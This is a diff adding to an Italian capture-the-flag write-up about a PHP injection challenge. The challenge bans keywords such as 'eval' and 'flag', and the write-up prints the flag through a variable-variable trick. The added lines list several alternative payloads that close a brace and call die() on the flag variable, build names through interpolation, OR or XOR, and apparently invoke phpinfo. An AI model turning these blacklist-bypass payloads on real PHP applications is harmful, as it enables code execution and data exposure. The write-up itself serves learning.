@@ -15,3 +15,17 @@ Tra le parole bannate NON ci sta print, quindi posso usare la funzione print, us
 $strings = ['eval', 'include', 'require', 'function', 'flag', 'echo'];
 
 Quindi facendo print(${$strings{4}}) sto facendo "print $flag" senza scrivere flag direttamente e risolvo la challenge.
+
+==============================================================================================0
+
+Altre sol:
+
+- "}; die(${$strings{4}});//"
+
+- "};die(${"fl{$o}ag"});//"
+
+- "} die(${"dlag" | "blag"});//"
+
+- "} {("AYBZXSX" ^ "1123567")();" # Qui c'è scritto Php info (da rivedere)
+
+- "}; ${$variables{0}}{0}(${$strings{4}}); ?>"
